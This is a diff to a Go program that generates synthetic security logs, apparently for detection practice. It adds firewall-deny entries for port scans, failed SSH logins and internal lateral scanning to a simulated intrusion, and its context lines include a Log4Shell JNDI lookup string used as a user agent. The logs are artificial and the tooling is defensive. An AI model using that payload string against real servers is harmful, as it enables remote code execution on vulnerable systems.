@@ -22,6 +22,11 @@ func syslog(at time.Time, host, app, msg string) Line {
 	return Line{"syslog", fmt.Sprintf("%s %s %s: %s", at.Format("Jan _2 15:04:05"), host, app, msg), at}
 }
 
+// firewall writes a connection the firewall blocked, as a Cisco ASA does.
+func firewall(at time.Time, src, dst string, port int) Line {
+	return Line{"network", fmt.Sprintf(`<164>%s fw-1 : %%ASA-4-106023: Deny tcp src outside:%s/%d dst inside:%s/%d by access-group "edge" [0x0, 0x0]`, at.Format("Jan 02 2006 15:04:05"), src, 40000+port%20000, dst, port), at}
+}
+
 func web(at time.Time, ip, method, uri string, status int, agent string) Line {
 	return Line{"nginx", fmt.Sprintf(`%s - - [%s] "%s %s HTTP/1.1" %d %d "-" "%s"`, ip, at.Format("02/Jan/2006:15:04:05 -0700"), method, uri, status, 200+len(uri)*37, agent), at}
 }
@@ -110,6 +115,8 @@ func Benign(r *rand.Rand, at time.Time) Line {
 		return aws(at, "iam", "AttachRolePolicy", "IAMUser", user, inside, map[string]any{"requestParameters": map[string]any{"policyArn": "arn:aws:iam::aws:policy/ReadOnlyAccess"}})
 	case n < 91:
 		return journal(at, host, "sudo", "/usr/bin/sudo", fmt.Sprintf("%s : TTY=pts/0 ; PWD=/home/%s ; USER=root ; COMMAND=/usr/bin/apt update", user, user))
+	case n < 92 && r.IntN(3) == 0: // the internet knocks all day
+		return firewall(at, fmt.Sprintf("198.18.%d.%d", r.IntN(200), 1+r.IntN(250)), "192.0.2.10", pick(r, []int{22, 23, 445, 3389, 8080}))
 	case n < 92:
 		return syslog(at, host, "CRON[311]", "(root) CMD (/usr/lib/sysstat/sa1 1 1)")
 	default:
@@ -141,6 +148,12 @@ func Attack(r *rand.Rand, end time.Time) []Line {
 		web(step(3*time.Second), scan, "GET", "/", 200, "${${lower:j}ndi:ldap://203.0.113.5/a}"),
 		web(step(5*time.Second), scan, "POST", "/uploads/avatar.php", 200, browser),
 	)
+	for i := range 25 { // looking for open ports
+		add(firewall(at, brute, "192.0.2.10", 20+i*13))
+	}
+	for range 9 {
+		add(Line{"network", fmt.Sprintf(`<166>%s fw-1 : %%ASA-6-605004: Login denied from %s/50122 to outside:192.0.2.1/ssh for user "admin"`, at.Format("Jan 02 2006 15:04:05"), brute), at})
+	}
 	users := []string{"admin", "root", "oracle", "test", "postgres", "ubuntu", "git", "backup", "ayse", "ftp"}
 	for i := range 24 { // password guessing
 		u := users[i%len(users)]
@@ -166,6 +179,9 @@ func Attack(r *rand.Rand, end time.Time) []Line {
 		journal(step(5*time.Second), "web-1", "sshd", "/usr/bin/logger", "Accepted publickey for ayse from 10.20.1.7 port 50122 ssh2"),
 		syslog(step(10*time.Second), "db-1", "sshd[991]", fmt.Sprintf("Accepted password for root from %s port 40200 ssh2", brute)),
 	)
+	for i := range 25 { // from web-1 the intruder looks around inside
+		add(firewall(at, "10.20.0.11", "10.20.0.30", 21+i*17), firewall(at, "10.20.0.11", fmt.Sprintf("10.20.0.%d", 40+i), 445))
+	}
 	// Cloud keys found on the server lead to the AWS account.
 	for range 6 {
 		add(consoleLogin(step(2*time.Second), "IAMUser", "deploy", brute, "Failure", "No"))
